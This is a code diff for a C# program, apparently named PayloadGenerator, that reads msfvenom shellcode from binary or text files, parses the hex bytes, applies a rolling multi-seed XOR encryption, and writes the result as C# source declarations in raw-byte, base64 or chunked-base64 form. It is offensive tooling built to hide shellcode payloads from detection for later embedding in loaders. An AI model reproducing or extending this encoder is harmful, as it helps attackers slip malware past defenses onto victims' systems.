@@ -2,25 +2,56 @@ using System;
 using System.Globalization;
 using System.Runtime.CompilerServices;
 using System.Text;
+using System.Text.RegularExpressions;
 
-if (args.Length == 0)
+if (args is not [var inputPath, var hexSeed, var outputPath, var encodingType])
 {
-    Console.WriteLine("Error: Please provide a file path as the first argument");
+    Console.WriteLine("[!] Usage: PayloadGenerator <path_to_msfvenom_text> <16_byte_hex_iv_seed> <output_file> <encoding_type>");
     return;
 }
 
-byte[] seed = new byte [] { {ivSeed} };
-
-{payload}
-
+hexSeed = hexSeed.Replace(" ", "").Replace("0x", "");
+byte[] seed = Convert.FromHexString(hexSeed);
+byte [] buf = null;
+if (inputPath.EndsWith(".bin"))
+{
+    Console.WriteLine($"Reading binary file from {inputPath}");
+    buf = await File.ReadAllBytesAsync(inputPath);
+}
+else if (inputPath.EndsWith(".cs") || inputPath.EndsWith(".txt") || inputPath.EndsWith(".c")) {
+    Console.WriteLine($"Reading C# source file from {inputPath}");
+    var rawText = await File.ReadAllTextAsync(inputPath);
+    buf = ParseHexString(rawText);
+}
+else
+{
+    Console.WriteLine($"Unsupported input file type: {inputPath}");
+    return;
+}
 byte [] encrypted = EncryptRollingXORMultiSeed(buf, seed);
-
+int chunkSize = 48;
 try
 {
-    string filePath = args[0];
-    string content = FormatAsCSharpDeclaration(encrypted);
+    string filePath = outputPath;
+    string content = string.Empty;
+    if (encodingType.ToLower() == "base64")
+    {
+        string base64Payload = Convert.ToBase64String(encrypted);
+        content = FormatStringToCode(base64Payload, seed);
+    }
+    else if (encodingType.ToLower() == "chunks")
+    {
+        string encryptedString = Convert.ToBase64String(encrypted);
+        List<string> chunks = ChunkString(encryptedString, chunkSize);
+        content = FormatChunksToCode(chunks, seed);
+    }
+    else
+    {
+        content = FormatBytesToCode(encrypted, seed);        
+    }
     File.WriteAllText(filePath, content);
     Console.WriteLine($"Successfully written content to {filePath}");
+
 }
 catch (Exception ex)
 {
@@ -139,4 +170,121 @@ static void DecryptRollingXORMultiSeed(byte[] encryptedShellcode, byte[] ivSeed)
             encryptedShellcode[i] ^= ivSeed[i];
         }
     }
+}
+
+static byte [] ParseHexString(string input)
+{
+    try
+    {
+        return ParseMsfvenomText(input);
+    }
+    catch (FormatException)
+    {
+        return ParseRawHexWithEscape(input);
+    }
+}
+
+static byte[] ParseMsfvenomText(string input)
+{
+    var matches = Regex.Matches(input, @"(?:0x)([0-9a-fA-F]{2})");
+    if (matches.Count is 0)
+        throw new FormatException("No valid hex character sequences detected inside the file structure.");
+
+    
+    // Direct conversion map pipeline to return a native byte array
+    return matches.Cast<Match>()
+                  .Select(m => Convert.ToByte(m.Groups[1].Value, 16))
+                  .ToArray();
+}
+
+static byte[] ParseRawHexWithEscape(string input)
+{
+    var matches = Regex.Matches(input, @"\\x([0-9a-fA-F]{2})");
+    if (matches.Count is 0)
+        throw new FormatException("No valid hex character sequences detected inside the file structure.");
+
+    return matches.Cast<Match>()
+                  .Select(m => Convert.ToByte(m.Groups[1].Value, 16))
+                  .ToArray();
+}
+
+
+// Slices string cleanly using modern ranges
+static List<string> ChunkString(string str, int maxChunkSize) =>
+    Enumerable.Range(0, (int)Math.Ceiling((double)str.Length / maxChunkSize))
+              .Select(i => str.Substring(i * maxChunkSize, Math.Min(maxChunkSize, str.Length - i * maxChunkSize)))
+              .ToList();
+
+static string FormatChunksToCode(List<string> chunkList, byte[] seed)
+{
+    var sb = new StringBuilder();
+        
+    var formattedSeed = string.Join(", ", seed.Select(b => $"0x{b:X2}"));    
+    sb.AppendLine("EncryptedPayload<List<string>, byte[]> payload = new EncryptedPayload<List<string>, byte[]>();");
+    sb.AppendLine("byte[] myIvSeed = new byte[] { " + formattedSeed + " };\n");
+    sb.AppendLine("List<string> myShellcode = new List<string>()");
+    sb.AppendLine("{");
+    
+    for (var i = 0; i < chunkList.Count; i++)
+    {
+        var comma = (i == chunkList.Count - 1) ? "" : ",";
+        sb.AppendLine($"    \"{chunkList[i]}\"{comma}");
+    }
+    
+    sb.AppendLine("};");
+    sb.AppendLine("payload.shellcode = myShellcode;");
+    sb.AppendLine("payload.ivSeed = myIvSeed;");
+    
+    return sb.ToString();
+}
+
+static string FormatBytesToCode(byte[] encryptedBytes, byte[] seed)
+{
+    var sb = new StringBuilder();
+        
+    var formattedSeed = string.Join(", ", seed.Select(b => $"0x{b:X2}"));    
+    sb.AppendLine("EncryptedPayload<byte[], byte[]> payload = new EncryptedPayload<byte[], byte[]>();");
+    sb.AppendLine("byte[] myIvSeed = new byte[] { " + formattedSeed + " };\n");
+    sb.AppendLine("byte[] myShellcode = new byte[]");
+    sb.AppendLine("{");
+    sb.Append("    "); // Initial indentation for clean code formatting
+
+    for (int i = 0; i < encryptedBytes.Length; i++)
+    {
+        // Format each byte into standard "0xXX" lowercase hex notation
+        sb.Append($"0x{encryptedBytes[i]:x2}");
+
+        // Append a comma and space for all items except the final byte
+        if (i < encryptedBytes.Length - 1)
+        {
+            sb.Append(", ");
+            
+            // Clean code wrap: Breaks the string onto a new line every 12 bytes
+            if ((i + 1) % 12 == 0)
+            {
+                sb.AppendLine();
+                sb.Append("    ");
+            }
+        }
+    }
+    sb.AppendLine();
+    sb.AppendLine("};");
+    sb.AppendLine("payload.shellcode = myShellcode;");
+    sb.AppendLine("payload.ivSeed = myIvSeed;");
+    
+    return sb.ToString();
+}
+
+static string FormatStringToCode(string base64String, byte[] seed)
+{
+    var sb = new StringBuilder();
+        
+    var formattedSeed = string.Join(", ", seed.Select(b => $"0x{b:X2}"));    
+    sb.AppendLine("EncryptedPayload<string, byte[]> payload = new EncryptedPayload<string, byte[]>();");
+    sb.AppendLine("byte[] myIvSeed = new byte[] { " + formattedSeed + " };\n");
+    sb.AppendLine("string myShellcode = @\"" + base64String + "\";");
+    sb.AppendLine("payload.shellcode = myShellcode;");
+    sb.AppendLine("payload.ivSeed = myIvSeed;");
+    
+    return sb.ToString();
 }
